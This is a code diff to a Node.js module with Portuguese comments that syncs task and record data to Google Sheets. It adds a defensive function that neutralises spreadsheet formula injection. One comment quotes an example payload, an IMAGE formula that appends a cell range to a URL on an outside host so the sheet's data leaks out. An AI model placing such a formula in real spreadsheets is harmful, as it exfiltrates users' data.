@@ -13,6 +13,11 @@ const fs = require("fs"), path = require("path"), https = require("https"), { UR
 
 const S = v => String(v == null ? "" : v).trim();
 const n = v => Number(v) || 0;
+// FÓRMULA INJETADA (02/12/2026): o Apps Script grava com setValues, e no Google Sheets um texto que começa com = + - @ vira
+// FÓRMULA — um registro "=IMAGE(\"https://fora/?\"&A2:A50)" mandaria os dados da planilha para fora. Todo texto que começa
+// assim vai com ' na frente (o Sheets mostra como texto puro; é a mesma proteção do CSV do painel). Números seguem números.
+const semFormula = v => typeof v === "string" && /^[\s]*[=+\-@]/.test(v) ? "'" + v : v;
+const limparAbas = abas => Object.fromEntries(Object.entries(abas).map(([k, linhas]) => [k, linhas.map(l => l.map(semFormula))]));
 
 function config() {
   if (process.env.PLANILHAS_URL && process.env.PLANILHAS_TOKEN) return { url: process.env.PLANILHAS_URL, token: process.env.PLANILHAS_TOKEN };
@@ -128,7 +133,7 @@ async function montarOperacao(dbx, empresa, canal, desde) {
       S(d.tipo), S(t.acao), t.preco_novo != null ? +n(t.preco_novo) : "", S(t.causa), S(t.obs), t.reacao_h != null ? +n(t.reacao_h).toFixed(1) : "",
       ORIGEM[S(t.origem)] || S(t.origem), S(t.demanda_id)];
   }));
-  return { operacao: opDe(empresa, canal), gestor: op ? S(op.gestor) : [...new Set(dem.map(d => S(d.gestor)))].join(", "), abas: { "Tarefas": tarefas, "Registros": registros }, datas: DATAS,
+  return { operacao: opDe(empresa, canal), gestor: op ? S(op.gestor) : [...new Set(dem.map(d => S(d.gestor)))].join(", "), abas: limparAbas({ "Tarefas": tarefas, "Registros": registros }), datas: DATAS,
     nTarefas: dem.length, nPendentes: dem.filter(d => !(tPor[S(d.id)] || []).length).length, nRegistros: trat.length };
 }
 
@@ -186,4 +191,4 @@ async function drenar(dbx, opts = {}) {
 
 const listar = cfg => chamar(cfg || config(), { acao: "listar" });
 
-module.exports = { config, montarOperacao, sincronizarOperacao, agendarPorDemanda, drenar, listar, desdePadrao };
+module.exports = { config, montarOperacao, sincronizarOperacao, agendarPorDemanda, drenar, listar, desdePadrao, semFormula };
